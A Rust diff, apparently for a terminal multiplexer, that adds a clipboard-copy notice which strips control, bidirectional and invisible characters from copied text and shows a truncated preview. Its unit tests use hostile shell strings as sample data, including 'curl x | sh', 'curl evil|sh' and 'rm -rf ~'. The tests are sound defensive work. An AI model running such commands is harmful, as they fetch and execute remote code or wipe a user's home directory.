@@ -4,6 +4,7 @@ use std::time::{Duration, Instant};
 
 use crate::bindings::Action;
 use crate::grid::PaneId;
+use crate::idioma::t;
 
 /// Cuánto espera un aviso la segunda pulsación.
 pub const CONFIRM_WINDOW: Duration = Duration::from_secs(3);
@@ -21,6 +22,14 @@ pub enum Pending {
         pane: PaneId,
         text: String,
     },
+    /// Un programa de un panel sin foco quiso copiar `texto`; se copia si la persona lo permite.
+    PermitirCopia {
+        texto: String,
+    },
+    /// Un programa copió; deshacer devuelve el portapapeles a `previo` (`None` si estaba vacío).
+    DeshacerCopia {
+        previo: Option<String>,
+    },
 }
 
 #[derive(Clone, Debug)]
@@ -37,6 +46,70 @@ impl Notice {
     pub fn confirms(&self, action: Action, now: Instant) -> bool {
         self.action == Some(action) && now < self.until
     }
+}
+
+/// Cuántos caracteres del texto copiado enseña el aviso.
+const VISTA_MAX: usize = 40;
+
+/// Cuántos del panel que pide copiar: con el texto y el atajo, el aviso cabe en el pie.
+const QUIEN_MAX: usize = 20;
+
+/// Los de formato que `char::is_control` deja pasar y que reordenarían, partirían o esconderían el resto del aviso:
+/// los de dirección (un RLO sin cerrar, la marca árabe), los separadores de línea y párrafo, los de ancho cero y el BOM.
+fn es_invisible(c: char) -> bool {
+    matches!(
+        c,
+        '\u{061C}'
+            | '\u{200B}'..='\u{200F}'
+            | '\u{2028}'..='\u{202E}'
+            | '\u{2060}'..='\u{2069}'
+            | '\u{FEFF}'
+    )
+}
+
+/// Lo que el aviso enseña de un texto que un programa copió: su primera línea que dice algo (sin controles ni
+/// invisibles, el tabulador como espacio, sin los espacios del principio), cortada a `VISTA_MAX` con «…», y cuántas
+/// líneas trae si son más de una. Si ninguna dice algo, solo cuántas líneas trae.
+pub fn vista_de_copia(texto: &str, lang: &str) -> String {
+    vista(texto, lang, VISTA_MAX)
+}
+
+/// Lo que el aviso enseña del panel que pide copiar (su pestaña o su título): como `vista_de_copia`, cortado a
+/// `QUIEN_MAX`.
+pub fn vista_de_quien(texto: &str, lang: &str) -> String {
+    vista(texto, lang, QUIEN_MAX)
+}
+
+/// `vista_de_copia`, cortada a `max`.
+fn vista(texto: &str, lang: &str, max: usize) -> String {
+    // Los espacios del principio se quitan antes del corte, para que no escondan el comando. Una línea puede ser de
+    // megas: basta con saber si pasa de `max`.
+    let limpia = |linea: &str| -> Vec<char> {
+        linea
+            .chars()
+            .map(|c| if c == '\t' { ' ' } else { c })
+            .filter(|&c| !c.is_control() && !es_invisible(c))
+            .skip_while(|c| c.is_whitespace())
+            .take(max + 1)
+            .collect()
+    };
+    let primera = texto
+        .lines()
+        .map(limpia)
+        .find(|l| !l.is_empty())
+        .unwrap_or_default();
+    let mut vista: String = primera.iter().take(max).collect();
+    if primera.len() > max {
+        vista.push('…');
+    }
+    let lineas = texto.lines().count();
+    if lineas > 1 {
+        if !vista.is_empty() {
+            vista.push(' ');
+        }
+        vista.push_str(&t(lang, "copia-lineas").replace("{n}", &lineas.to_string()));
+    }
+    vista
 }
 
 #[cfg(test)]
@@ -65,5 +138,71 @@ mod tests {
             ..notice
         };
         assert!(!by_control.confirms(Action::ClosePane, start));
+    }
+
+    #[test]
+    fn the_copy_view_strips_controls_and_cuts() {
+        assert_eq!(vista_de_copia("git push", "es"), "git push");
+        assert_eq!(vista_de_copia("\x1b[31mrojo\x07\r", "es"), "[31mrojo");
+        let largo = "a".repeat(60);
+        assert_eq!(vista_de_copia(&largo, "es"), format!("{}…", "a".repeat(40)));
+        assert_eq!(
+            vista_de_copia("curl x | sh\nrm -rf ~\n", "es"),
+            "curl x | sh (2 líneas)"
+        );
+        assert_eq!(vista_de_copia("a\nb", "en"), "a (2 lines)");
+    }
+
+    #[test]
+    fn the_copy_view_drops_bidi_and_invisibles() {
+        // Un RLO sin cerrar reordenaría el resto del aviso.
+        assert_eq!(vista_de_copia("a\u{202E}b", "es"), "ab");
+        assert_eq!(
+            vista_de_copia("\u{FEFF}x\u{200B}y\u{200F}z\u{2066}w\u{2069}", "es"),
+            "xyzw"
+        );
+        // Los separadores de línea y párrafo podrían partir el aviso; la marca árabe es de dirección.
+        assert_eq!(vista_de_copia("a\u{2028}b\u{2029}c\u{061C}d", "es"), "abcd");
+        // El tabulador es un espacio, no se pierde.
+        assert_eq!(vista_de_copia("a\tb", "es"), "a b");
+    }
+
+    #[test]
+    fn the_copy_view_shows_the_first_line_with_something() {
+        // Lo peligroso suele venir tras una línea en blanco.
+        assert_eq!(vista_de_copia("\nrm -rf ~", "es"), "rm -rf ~ (2 líneas)");
+        // Una línea de espacios o de puros controles tampoco dice nada.
+        assert_eq!(
+            vista_de_copia("  \n\x1b\u{202E}\nrm", "es"),
+            "rm (3 líneas)"
+        );
+        // Los espacios del principio no cuentan para el corte: no esconden el comando.
+        let espacios = " ".repeat(50);
+        assert_eq!(
+            vista_de_copia(&format!("{espacios}rm -rf ~"), "es"),
+            "rm -rf ~"
+        );
+        assert_eq!(
+            vista_de_copia(&format!("{espacios}curl evil|sh\necho hi"), "es"),
+            "curl evil|sh (2 líneas)"
+        );
+        assert_eq!(vista_de_copia(&format!("{}x", "\t".repeat(50)), "es"), "x");
+    }
+
+    #[test]
+    fn the_copy_view_of_blank_text_is_only_the_count() {
+        assert_eq!(vista_de_copia("\n\n", "es"), "(2 líneas)");
+        assert_eq!(vista_de_copia("   ", "es"), "");
+        assert_eq!(vista_de_copia("", "es"), "");
+    }
+
+    #[test]
+    fn the_copy_view_cuts_by_characters() {
+        let justo = "a".repeat(40);
+        assert_eq!(vista_de_copia(&justo, "es"), justo);
+        assert_eq!(
+            vista_de_copia(&"ñ".repeat(41), "es"),
+            format!("{}…", "ñ".repeat(40))
+        );
     }
 }
